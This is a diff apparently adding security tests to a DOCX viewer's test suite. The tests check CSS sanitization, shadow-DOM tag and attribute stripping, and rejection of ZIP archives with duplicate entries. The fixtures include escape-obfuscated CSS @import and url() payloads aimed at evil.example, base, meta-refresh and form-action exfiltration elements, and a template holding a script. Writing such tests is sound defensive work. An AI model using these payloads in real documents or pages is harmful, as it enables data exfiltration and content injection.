@@ -585,4 +585,139 @@ describe('DocxViewer and docxViewerPlugin', () => {
       expect(sizer?.getAttribute('style')).toContain('height: 900px')
     })
   })
+
+  it('uses WCAG AA accent foreground token on active find highlight in SHADOW_THEME_STYLES', async () => {
+    const docxBytes = await buildMinimalDocx({ paragraphs: ['Find contrast token check'] })
+    const { container } = render(
+      <DocxViewer source={{ kind: 'bytes', bytes: docxBytes }} name="contrast.docx" />
+    )
+
+    await waitFor(() => {
+      const host = container.querySelector('[data-slot="docx-shadow-host"]')
+      expect(host?.shadowRoot?.textContent).toContain('Find contrast token check')
+    })
+
+    const shadowRoot = container.querySelector('[data-slot="docx-shadow-host"]')?.shadowRoot
+    const themeCss = shadowRoot?.querySelector('style[data-kumi-docx-theme]')?.textContent ?? ''
+    expect(themeCss).toContain('mark[data-kumi-find-mark][data-active]')
+    expect(themeCss).toContain('color: var(--kumi-accent-fg, #ffffff)')
+    expect(themeCss).not.toContain('color: #111317')
+  })
+
+  it('preserves legitimate CSS string escapes (quotes, backslashes, literal comments) while blocking smuggling', () => {
+    const cssWithStringEscapes = [
+      'li::before { content: "\\""; }',
+      'p::after { content: "\\\\"; }',
+      'span::before { content: "a\\"b\\\\c"; }',
+      "em::before { content: '\\'\\\\'; }",
+      'div::before { content: "/* keep literal */"; }',
+      '.smuggled-quote { --x: \\22; background: u\\2f *x*\\2f rl(https://evil.example/a.png); }',
+      '@\\69\\2f *x*\\2f mport url("https://evil.example/leak.css");'
+    ].join('\n')
+
+    const clean = sanitizeDocxCss(cssWithStringEscapes)
+    expect(clean).toContain('content: "\\""')
+    expect(clean).toContain('content: "\\\\"')
+    expect(clean).toContain('content: "a\\"b\\\\c"')
+    expect(clean).toContain("content: '\\'\\\\'")
+    expect(clean).toContain('content: "/* keep literal */"')
+    expect(clean.toLowerCase()).not.toContain('evil.example')
+    expect(clean.toLowerCase()).not.toContain('@import')
+  })
+
+  it('strips base, meta, form, template, audio, video, source, math tags and background, poster, and non-img src attributes', () => {
+    const inertDoc = document.implementation.createHTMLDocument('')
+    const root = inertDoc.createElement('div')
+    root.innerHTML = [
+      '<base href="https://evil.example/" />',
+      '<meta http-equiv="refresh" content="0;url=https://evil.example/" />',
+      '<form action="https://evil.example/submit"><input name="secret" /></form>',
+      '<template><script>alert(1)</script></template>',
+      '<audio src="https://evil.example/a.mp3"><source src="https://evil.example/a.ogg" /></audio>',
+      '<video poster="https://evil.example/poster.png" src="https://evil.example/v.mp4"><source src="https://evil.example/v.webm" /></video>',
+      '<math><mi>x</mi></math>',
+      '<table id="tbl" background="https://evil.example/tbl.png"><tbody><tr><td id="cell" background="https://evil.example/td.png">Safe Cell</td></tr></tbody></table>',
+      '<div id="attr-host" poster="https://evil.example/p.png" src="https://evil.example/d.js" srcset="https://evil.example/2x.png 2x">Safe Div</div>',
+      '<input id="img-input" type="image" src="blob:https://app.example/input-blob" />',
+      '<svg xmlns="http://www.w3.org/2000/svg"><image id="svg-img" src="https://evil.example/svg.png" href="blob:https://app.example/svg-ok" /></svg>',
+      '<img id="safe-img" src="blob:https://app.example/ok" />'
+    ].join('')
+
+    hardenRenderedShadowDom(root)
+
+    expect(root.querySelector('base')).toBeNull()
+    expect(root.querySelector('meta')).toBeNull()
+    expect(root.querySelector('form')).toBeNull()
+    expect(root.querySelector('template')).toBeNull()
+    expect(root.querySelector('audio')).toBeNull()
+    expect(root.querySelector('video')).toBeNull()
+    expect(root.querySelector('source')).toBeNull()
+    expect(root.querySelector('math')).toBeNull()
+
+    expect(root.querySelector('#tbl')?.hasAttribute('background')).toBe(false)
+    expect(root.querySelector('#cell')?.hasAttribute('background')).toBe(false)
+    expect(root.querySelector('#cell')?.textContent).toBe('Safe Cell')
+
+    const attrHost = root.querySelector('#attr-host')
+    expect(attrHost?.hasAttribute('poster')).toBe(false)
+    expect(attrHost?.hasAttribute('src')).toBe(false)
+    expect(attrHost?.hasAttribute('srcset')).toBe(false)
+    expect(attrHost?.textContent).toBe('Safe Div')
+
+    expect(root.querySelector('#img-input')?.hasAttribute('src')).toBe(false)
+    expect(root.querySelector('#svg-img')?.hasAttribute('src')).toBe(false)
+    expect(root.querySelector('#svg-img')?.getAttribute('href')).toBe(
+      'blob:https://app.example/svg-ok'
+    )
+    expect(root.querySelector('#safe-img')?.getAttribute('src')).toBe('blob:https://app.example/ok')
+    expect(root.innerHTML.toLowerCase()).not.toContain('evil.example')
+  })
+
+  it('rejects duplicate ZIP entry names (exact, case-variant, and path-normalized) with INVALID_ARCHIVE', async () => {
+    // 1. Exact duplicate entry names crafted by patching two distinct same-length filenames in a valid ZIP.
+    const rawZip = await buildZipArchive([
+      { name: 'word/doc1.xml', content: '<w:document/>', level: 0 },
+      { name: 'word/doc2.xml', content: '<w:document/>', level: 0 }
+    ])
+    const dupZip = rawZip.slice()
+    const needle = new TextEncoder().encode('word/doc2.xml')
+    const replacement = new TextEncoder().encode('word/doc1.xml')
+    let patchCount = 0
+    for (let i = 0; i <= dupZip.length - needle.length; i += 1) {
+      let match = true
+      for (let j = 0; j < needle.length; j += 1) {
+        if (dupZip[i + j] !== needle[j]) {
+          match = false
+          break
+        }
+      }
+      if (match) {
+        dupZip.set(replacement, i)
+        patchCount += 1
+      }
+    }
+    expect(patchCount).toBe(2)
+
+    await expect(preflightAndSanitizeDocxZip(dupZip)).rejects.toSatisfy(
+      (err: unknown) => err instanceof DocxPreflightError && err.code === 'INVALID_ARCHIVE'
+    )
+
+    // 2. Case-variant duplicate entry names violate OPC uniqueness.
+    const caseDupZip = await buildZipArchive([
+      { name: 'word/document.xml', content: '<w:document/>' },
+      { name: 'WORD/DOCUMENT.XML', content: '<w:document/>' }
+    ])
+    await expect(preflightAndSanitizeDocxZip(caseDupZip)).rejects.toSatisfy(
+      (err: unknown) => err instanceof DocxPreflightError && err.code === 'INVALID_ARCHIVE'
+    )
+
+    // 3. Path-normalized duplicate entry names (`word/./document.xml`).
+    const dotDupZip = await buildZipArchive([
+      { name: 'word/document.xml', content: '<w:document/>' },
+      { name: 'word/./document.xml', content: '<w:document/>' }
+    ])
+    await expect(preflightAndSanitizeDocxZip(dotDupZip)).rejects.toSatisfy(
+      (err: unknown) => err instanceof DocxPreflightError && err.code === 'INVALID_ARCHIVE'
+    )
+  })
 })
